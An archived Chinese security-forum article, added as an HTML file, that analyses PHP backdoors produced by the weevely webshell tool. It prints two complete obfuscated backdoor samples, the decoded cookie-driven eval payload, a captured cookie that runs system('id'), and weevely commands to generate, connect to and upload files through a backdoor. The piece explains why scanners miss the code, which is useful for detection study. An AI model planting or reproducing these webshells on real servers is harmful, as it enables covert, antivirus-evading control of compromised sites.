@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PHP后门生成工具weevely分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PHP后门生成工具weevely分析</h1>
+
+<div class="meta">
+
+作者：唐门三少
+
+<br>
+
+发布时间：2012-10-19 11:07:31
+
+<br>
+
+浏览：6805
+
+&nbsp;&nbsp;
+
+评论：39
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PHP后门生成工具weevely分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-10-19 11:07:31</span>
+<span class="meta_comments"><a href="articles-20942.html#comments">39</a></span>
+                        <span class="meta_author"><a href="members-profile-5945.html" title="唐门三少" rel="author" class="article-meta-data"><i class="fa fa-user"></i>唐门三少</a></span>
+                        <span class="meta_eyes">6805</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+最近闲的蛋疼，玩了下weevely这个工具，感觉还是蛮强大的，防查杀，连接也是加密的。感兴趣的朋友看正文吧。<br>
+<br>
+<strong><font size="4">0x01 摘要</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;weevely是一款针对PHP的webshell的自由软件，可用于模拟一个类似于telnet的连接shell，weevely通常用于web程序的漏洞利用，隐藏后门或者使用类似telnet的方式来代替web 页面式的管理，weevely生成的服务器端php代码是经过了base64编码的，所以可以骗过主流的杀毒软件和IDS，上传服务器端代码后通常可以通过weevely直接运行。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;weevely所生成的PHP后门所使用的方法是现在比较主流的base64加密结合字符串变形技术，后门中所使用的函数均是常用的字符串处理函数，被作为检查规则的eval，system等函数都不会直接出现在代码中，从而可以致使后门文件绕过后门查找工具的检查。使用暗组的Web后门查杀工具进行扫描，结果显示该文件无任何威胁，如下图。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1210/12101914080e97188693434fbc.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1210/12101914080e97188693434fbc.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;在本篇文章中，将针对其所生成的PHP后门进行分析，浅析其绕过后门查杀工具的原理，以及其运行与客户端交互的执行过程。<br>
+<strong><font size="4">0x02 后门代码分析</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;先看下这个工具在相同条件下生成的两个后门的代码，<br>
+<font size="4"><strong>backdoor1.php</strong></font><div id="code0"><pre><code class="php">&lt;?php<br>
+$jr="e2luaVay9zZXQoJ2Vycaym9yX2xvayZycsayICaycvZGV2L251bGwnKTsaykayaayz0nayc3QnO2VjaG8aygJzwnLiRrLic+Jzt";<br>
+$pxn="ldmayFaysKayGJhcay2U2NF9kZWNvZGayUocHJlZ19yZXBsYWNlKGFycmF5KCcvW15cdz1cc10vJywnL1ayxzayLyaycpLCBhcnJheSgn";<br>
+$gip = str_replace("b","","bsbtbrb_rebplbabcbe");<br>
+$pjp="JyaywnKyaycaypLCBqbay2luKayGayFycmF5ayX3NsaWNlKCRhLCRjKCayRhKSay0zKSaykpKSk7ZayWNobyayAnPC8nLiRrLic+Jzt9";<br>
+$esx="JayGM9Jay2NvaydW5ay0JzayskYT0kX0NPT0aytJRTtpZihyZXNlaydCgaykYSk9PaySd0ZScgJiayYgJayGMoJGEpPjMpay";<br>
+$ld = $gip("bh", "", "bhbbhabhsbhebh6bh4bh_bhdbhebhcobhde");<br>
+$zjr = $gip("h","","hchrhehahthe_fhuhnhchthihohn");<br>
+$oj = $zjr('', $ld($gip("ay", "", $esx.$jr.$pxn.$pjp))); $oj();<br>
+?&gt;</code></pre></div><font size="4"><strong>backdoor2.php</strong></font><div id="code1"><pre><code class="php">&lt;?php<br>
+$poj="GJhc2U2NFcgh9kZcghWNvZGUocHJlcghZcgh19yZXBsYWNcghlKGFycmF5KCcvW15cdz1cc10vJywnL1xzLycpLCBhcnJheSgncghJy";<br>
+$qir="JGM9J2NvdW50JzskcghYT0kX0NcghPT0tJRTtpZihyZXNldCgkYcghSk9PSd0ZScgJiYgJcghGMoJGEpPjMpe2luaVcgh";<br>
+$eg = str_replace("j","","sjtrj_jrjejpjljajcje");<br>
+$sh="wnKycpLCBqb2luKGFcghycmF5X3NcghscghaWNlKCRhLCRjKCRhKS0zKSkcghpKSk7ZWNobyAcghnPC8nLiRrLic+Jzt9";<br>
+$cfw="9zZXcghQoJ2Vycm9yX2xvZycsICccghvZcghGV2L251cghbGwnKTskaz0nc3QcghnO2VjaG8gJzwnLiRrcghLic+JztldmFsK";<br>
+$pf = $eg("z", "", "zbzazse6z4_zdzezcozdze");<br>
+$wvu = $eg("w","","cwrwewatwew_wfwuwnwcwtwiwown");<br>
+$qfr = $wvu('', $pf($eg("cgh", "", $qir.$cfw.$poj.$sh))); $qfr();<br>
+?&gt;</code></pre></div>对比两篇代码，首先发现变量名不同，说明变量名是随机生成的，通过多次的生成查看，能够确定变量名是有两到三个随机字符组成的（不包含下划线）。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;下面我们通过backdoor1.php代码来看下，后门程序执行的过程。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;首先定义$jr和$pxn的字符串变量，然后通过str_replace函数去除“bsbtbrb_rebplbabcbe”字符串中的b，赋给$gip，即$gip=str_replace。在此之后，调用str_replace函数时，均用$gip来代替，这样做的目的应该是避免多次出现str_replace，从而导致查杀程序关注。在对比一下backdoor2.php，发现在backdoor.php中这条语句，用“j”代替了“b”，说明这个间隔字符也是随机生成的。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;再向下面看，定义$pjp和$esx字符串变量后，通过前面说的$gip变量执行str_replace函数功能，赋$Id值为base64_decode，赋$zjr值为create_function。和之前的$gip变量一样，间隔字符也是随机生成的。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;最重要的就是最后的这一行代码了，之前的内容都是来为这行的执行进行准备的。我们来分析下它的内容<div id="code2"><pre><code class="php">$oj = $zjr('', $ld($gip("ay", "", $esx.$jr.$pxn.$pjp)));</code></pre></div>先将前面我们分析过的变量对照这句中进行下转换<div id="code3"><pre><code class="php">$oj = create_function('', base64_decode(str_replace("ay", "", $esx.$jr.$pxn.$pjp)));</code></pre></div>四个字符串变量的内容太长了，自己一个个去找太麻烦了，我修改了下代码，添加这样一条语句<div id="code4"><pre><code class="php">print base64_decode(str_replace("ay", "", $esx.$jr.$pxn.$pjp);</code></pre></div>来查看str_replace执行后的样子，结果如下图<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1210/1210191102e714d139f44a51e4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1210/1210191102e714d139f44a51e4.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;代码内容如下<div id="code5"><pre><code class="php">$c='count';<br>
+$a=$_COOKIE;<br>
+if(reset($a)=='te' &amp;&amp; $c($a)&gt;3)<br>
+{<br>
+ini_set('error_log', '/dev/null');<br>
+$k='st';<br>
+echo'&lt;'.$k.'&gt;';<br>
+eval(base64_decode(preg_replace(array('/[^\w=\s]/','/\s/'), array('','+'), join(array_slice($a,$c($a)-3)))));<br>
+echo '&lt;/'.$k.'&gt;';<br>
+}</code></pre></div>执行过程为，通过赋予$c值为count，为后面执行count函数做准备，然后提取客户端提交的cookie内容赋给$a。通过判断cookie中第一个内容值是否为te，且cookie内容是否大于3。符合条件则，设置错误日志不保存，定义$k值为st，作为返回数据的开始和结束标识。然后对cookie的倒数第3条内容进行组合和正则替换，下面通过从Wireshark抓取的一条交互数据来说明执行过程。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;抓取的cookie数据内容为<div id="code6"><pre><code class="php">PREF=te; USR=mCvD4rtLQ7ngeBvD; SID=c3lzd&amp;GV; SESSID=?t@K-Cdp; USRID=ZCAyP-i/Yx#J-y?k7</code></pre></div>执行过程中将SID，SESSID，USRID的值合并为<div id="code7"><pre><code class="php">c3lzd&amp;GV?t@K-CdpZCAyP-i/Yx#J-y?k7</code></pre></div>通过正则替换将非字母数据剔除，空白符数据用“+”替代得到内容：<div id="code8"><pre><code class="php">c3lzdGVtKCdpZCAyPiYxJyk7</code></pre></div>base64解密后内容为“system('id 2&gt;&amp;1');”，之后eval执行这条语句，也不用再说什么了。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;代码分析到这里也就差不多了，稍微要提一下的是，我在生成这个PHP后门时，密码设置的是test，所以他在代码中它会校验cookie第一个内容的值是否为te。但是，如果输入tes这样的内容当做密码来连接后门时，会出现错误。抓包分析了下，应该是客户在连接的过程中会有一个加密校验的过程，这个过程是怎么进行的，能力有限，分析不出来。不过可以肯定的是，这个程序生成的后门即使有人得到了我们的PHP后门代码，他们也不能使用。<br>
+<strong><font size="4">0x03 Weevely使用方法简介</font></strong><br>
+<strong>1.&nbsp; &nbsp; &nbsp; &nbsp; 生成PHP后门</strong><br>
+./weevely.py generate test ~/backdoor.php&nbsp;&nbsp;<br>
+/*<br>
+这句话的意思是生成一个密码为test的后门文件并保存为用户目录中的<br>
+backdoor.php。路径信息也可以省略，如果省略生成文件则放在当前所<br>
+在目录下<br>
+*/<br>
+<strong>2.&nbsp; &nbsp; &nbsp; &nbsp; 连接后门</strong><br>
+./weevely.py <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fbackdoor.php" target="_blank">http://127.0.0.1/backdoor.php</a> test<br>
+<strong>3.&nbsp; &nbsp; &nbsp; &nbsp; 应用内置模块</strong><br>
+这里以上传文件为示例，在连接成功后的shell中输入<br>
+:file.uplaod /root/exploit.c exploit.c<br>
+/*其中第一个参数为本地文件路径（要用绝对路径），第二个参数为远程路径*/<br>
+<strong><font size="4">0x04 总结</font></strong><br>
+1.&nbsp; &nbsp; &nbsp; &nbsp; Weevely比较明显的局限性在于，他只能生成PHP的后门文件<br>
+2.&nbsp; &nbsp; &nbsp; &nbsp; 加密连接过程要依赖于客户端。如果在未知密码的情况下，获得后门文件，可以针对这个后门文件自己编写一个简单的客户端，无需密码，也可连接这个后门<br>
+3.&nbsp; &nbsp; &nbsp; &nbsp; 检查这种类型的后门难度很大，全篇代码中只出现过一个str_replace函数的使用，其他的函数都是通过变量整合的方法来调用。而且敏感的字符串都会通过随机字符串进行间隔，很难找到其特征，唯一的方法就是从行为上分析，文件是否有害。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/45_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5945.html"><span>唐门三少</span></a><span class="posts">17篇文章</span><span class="posts">105篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/iamtang3" target="_blank"></a><li><a href="http://weibo.com/iamtang3" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/iamtang3" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
